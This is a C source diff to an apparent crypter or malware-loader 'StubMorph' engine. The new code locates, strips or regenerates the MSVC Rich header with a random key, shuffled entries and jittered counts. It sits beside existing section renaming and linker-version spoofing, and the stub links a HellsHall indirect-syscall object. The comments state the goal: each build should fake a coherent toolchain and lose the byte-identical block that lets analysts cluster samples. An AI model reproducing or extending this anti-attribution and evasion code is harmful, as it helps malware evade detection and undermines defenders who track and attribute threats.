@@ -104,26 +104,129 @@ static int Morph_RenameSections(PIMAGE_SECTION_HEADER pSec, WORD nSec, int profi
     return nRenamed;
 }
 
-/* Rich header strip — the MSVC Rich block (DanS..Rich+key) ties the binary to
- * a Microsoft toolchain, contradicting a drawn MinGW/Delphi/NSIS section
- * profile.  Layout: [DanS^key][compid^key count^key]...["Rich"][key].
- * Located by the ASCII "Rich" dword; DanS sits XORed with the key before it. */
-static int Morph_StripRich(BYTE* pPe, DWORD peSize, DWORD eLfanew) {
-    if (eLfanew < 0x40 || eLfanew > peSize) return 0;
-    const DWORD kRichSig = 0x68636952;  /* "Rich" LE */
-    const DWORD kDanSSig = 0x536E6144;  /* "DanS" LE */
-    for (DWORD i = 0x40; i + 8 <= eLfanew; i += 4) {
-        if (*(DWORD*)(pPe + i) != kRichSig) continue;
-        DWORD key   = *(DWORD*)(pPe + i + 4);
-        DWORD danSX = kDanSSig ^ key;
-        for (DWORD j = i - 4; j >= 0x40; j -= 4) {
-            if (*(DWORD*)(pPe + j) != danSX) continue;
-            memset(pPe + j, 0, (i + 8) - j);
-            return 1;
+/* ---- Rich header -------------------------------------------------------
+ *
+ * Every real MSVC binary carries a Rich block in the slack between the DOS
+ * stub text and e_lfanew; GNU ld, Borland and the NSIS stub never do.  The
+ * block is keyed, so it reads as noise until the plaintext 32-bit key after
+ * "Rich" is applied:
+ *
+ *   DanS^k  pad^k pad^k pad^k  (compid^k  count^k)*  "Rich"  k
+ *
+ * compid = (product_id << 16) | build.  The high half is the tool family —
+ * 0x0102 linker, 0x0103 MASM, 0x0104 C, 0x0105 C++, 0x00FF cvtres, 0x0101
+ * import record — and the low half is the build of the toolset that produced
+ * the object (14.44.35229 -> 35229, the last field of the cl.exe version).
+ * count is the number of objects that tool contributed to the link.
+ */
+#define RICH_TAG_DANS 0x536E6144u   /* "DanS" little-endian */
+#define RICH_TAG_RICH 0x68636952u   /* "Rich" little-endian */
+
+typedef struct {
+    DWORD start;   /* DanS tag            */
+    DWORD end;     /* past the plaintext key */
+    DWORD build;   /* toolset build, low half of the first compid */
+} RICH_BLOCK;
+
+static DWORD Morph_RdU32(const BYTE* p) {
+    DWORD v;
+    memcpy(&v, p, sizeof v);
+    return v;
+}
+
+static void Morph_WrU32(BYTE* p, DWORD v) {
+    memcpy(p, &v, sizeof v);
+}
+
+/* Scan for the plaintext "Rich" tag in the header slack, then walk back to the
+ * DanS tag XORed with the key stored after it.  An accidental "Rich" dword in
+ * the DOS stub text fails the follow-up checks: the three padding dwords must
+ * decode to zero and the entry span must be a whole number of 8-byte pairs. */
+static BOOL Morph_FindRich(const BYTE* pPe, DWORD eLfanew, RICH_BLOCK* out) {
+    const DWORD kHead = 16;   /* DanS + three keyed zero dwords */
+    if (eLfanew < 0x40 + kHead + 8) return FALSE;
+    for (DWORD rich = 0x40 + kHead; rich + 8 <= eLfanew; rich += 4) {
+        if (Morph_RdU32(pPe + rich) != RICH_TAG_RICH) continue;
+        DWORD key   = Morph_RdU32(pPe + rich + 4);
+        DWORD danSX = RICH_TAG_DANS ^ key;
+        for (DWORD d = rich - 4; d >= 0x40; d -= 4) {
+            if (Morph_RdU32(pPe + d) != danSX) continue;
+            if ((Morph_RdU32(pPe + d + 4) ^ key) | (Morph_RdU32(pPe + d + 8) ^ key) |
+                (Morph_RdU32(pPe + d + 12) ^ key)) return FALSE;
+            if (((rich - d - kHead) & 7) != 0) return FALSE;
+            out->start = d;
+            out->end   = rich + 8;
+            out->build = (rich > d + kHead) ? (Morph_RdU32(pPe + d + kHead) ^ key) & 0xFFFFu : 0;
+            return TRUE;
         }
-        return 0;  /* Rich found but DanS missing — leave untouched */
+        return FALSE;   /* "Rich" without a matching DanS — not a Rich block */
     }
-    return 0;
+    return FALSE;
+}
+
+/* Strip — the region ends up zeroed, which is exactly how a GNU ld / Borland /
+ * NSIS binary looks, since none of them emit a Rich block at all. */
+static int Morph_StripRich(BYTE* pPe, DWORD eLfanew) {
+    RICH_BLOCK r;
+    if (!Morph_FindRich(pPe, eLfanew, &r)) return 0;
+    memset(pPe + r.start, 0, r.end - r.start);
+    return 1;
+}
+
+/* Synthesize — the MSVC profile claims an MSVC toolchain, so the block cannot
+ * be absent, but the stub's own copy is byte-identical in every sample (same
+ * key, same compids, same counts) and therefore a cluster anchor across
+ * builds.  Rebuild it around the stub's real toolset build with a fresh key,
+ * a shuffled entry order and jittered object counts.
+ *
+ * Product mix = what this link actually contributes: one linker record, one
+ * MASM object (HellsHall.asm), the C objects and the C++ ones.  A CRT-free,
+ * resource-free /NODEFAULTLIB link adds no cvtres (0x00FF) or import (0x0101)
+ * record — the stub's original block agrees.
+ * Returns the number of entries written, 0 when there was nothing to rebuild. */
+static int Morph_SynthRich(BYTE* pPe, DWORD eLfanew, DWORD* pBuild) {
+    RICH_BLOCK old;
+    if (!Morph_FindRich(pPe, eLfanew, &old)) return 0;
+    if (old.build < 0x4000 || old.build > 0xA000) return 0;   /* not a 14.x toolset build */
+
+    WORD product[4] = { 0x0102, 0x0103, 0x0104, 0x0105 };     /* LNK, MASM, C, C++ */
+    WORD count[4];
+    count[0] = 1;
+    count[1] = 1;
+    count[2] = (WORD)(12 + Morph_U32() % 7);                  /* 14 C objects linked */
+    count[3] = (WORD)(2 + Morph_U32() % 3);                   /* 3 C++ objects linked */
+
+    /* Objects reach the linker in link order, so the entry order is arbitrary. */
+    for (int i = 3; i > 0; i--) {
+        int j = (int)(Morph_U32() % (DWORD)(i + 1));
+        WORD t = product[i]; product[i] = product[j]; product[j] = t;
+        t = count[i]; count[i] = count[j]; count[j] = t;
+    }
+
+    DWORD n = 4;
+    while (n > 0 && old.start + 16 + n * 8 + 8 > eLfanew) n--;
+    if (!n) return 0;
+
+    DWORD key = Morph_U32();
+    if (!key) key = 1;
+
+    memset(pPe + old.start, 0, eLfanew - old.start);           /* old block + its padding */
+    BYTE* p = pPe + old.start;
+    Morph_WrU32(p,      RICH_TAG_DANS ^ key);
+    Morph_WrU32(p + 4,  key);                                  /* zero ^ key */
+    Morph_WrU32(p + 8,  key);
+    Morph_WrU32(p + 12, key);
+    DWORD off = old.start + 16;
+    for (DWORD i = 0; i < n; i++) {
+        Morph_WrU32(pPe + off,     (((DWORD)product[i] << 16) | old.build) ^ key);
+        Morph_WrU32(pPe + off + 4, (DWORD)count[i] ^ key);
+        off += 8;
+    }
+    Morph_WrU32(pPe + off,     RICH_TAG_RICH);
+    Morph_WrU32(pPe + off + 4, key);
+
+    *pBuild = old.build;
+    return (int)n;
 }
 
 static int Morph_Islands(BYTE* p, DWORD size) {
@@ -191,9 +294,24 @@ BOOL StubMorph_Apply(BYTE* pPe, DWORD peSize) {
         pNt->OptionalHeader.MinorLinkerVersion = kLinkerByProfile[profile][1];
     }
 
-    /* Profile 0 keeps the MSVC story, Rich included; any other toolchain
-     * profile would contradict the Rich block, so strip it. */
-    int nRich = (profile != 0) ? Morph_StripRich(pPe, peSize, (DWORD)pDos->e_lfanew) : 0;
+    /* Rich block coherence per profile: profile 0 claims an MSVC toolchain,
+     * whose binaries always carry one — regenerate it with a per-build key
+     * instead of keeping the stub's byte-identical copy.  Profiles 1-3 claim
+     * toolchains that never emit a Rich block, so a zeroed region is what
+     * those look like. */
+    char richLog[48];
+    if (profile == 0) {
+        DWORD richBuild = 0;
+        int nEnt = Morph_SynthRich(pPe, (DWORD)pDos->e_lfanew, &richBuild);
+        if (nEnt > 0)
+            snprintf(richLog, sizeof richLog, "synth(build=%lu, entries=%d)",
+                     (unsigned long)richBuild, nEnt);
+        else
+            snprintf(richLog, sizeof richLog, "absent");
+    } else {
+        snprintf(richLog, sizeof richLog, "%s",
+                 Morph_StripRich(pPe, (DWORD)pDos->e_lfanew) ? "stripped" : "absent");
+    }
 
     IMAGE_DATA_DIRECTORY* pDbg =
         &pNt->OptionalHeader.DataDirectory[IMAGE_DIRECTORY_ENTRY_DEBUG];
@@ -206,9 +324,9 @@ BOOL StubMorph_Apply(BYTE* pPe, DWORD peSize) {
 
     int nIsl = Morph_Islands(pPe, peSize);
 
-    printf("[+] StubMorph: TimeDateStamp=0x%08X  section_profile=%d  sections_renamed=%d  linker=%u.%u  islands=%d  rich_stripped=%d\n",
+    printf("[+] StubMorph: TimeDateStamp=0x%08X  section_profile=%d  sections_renamed=%d  linker=%u.%u  islands=%d  rich=%s\n",
            ts, profile, nRenamed,
            pNt->OptionalHeader.MajorLinkerVersion, pNt->OptionalHeader.MinorLinkerVersion,
-           nIsl, nRich);
+           nIsl, richLog);
     return TRUE;
 }
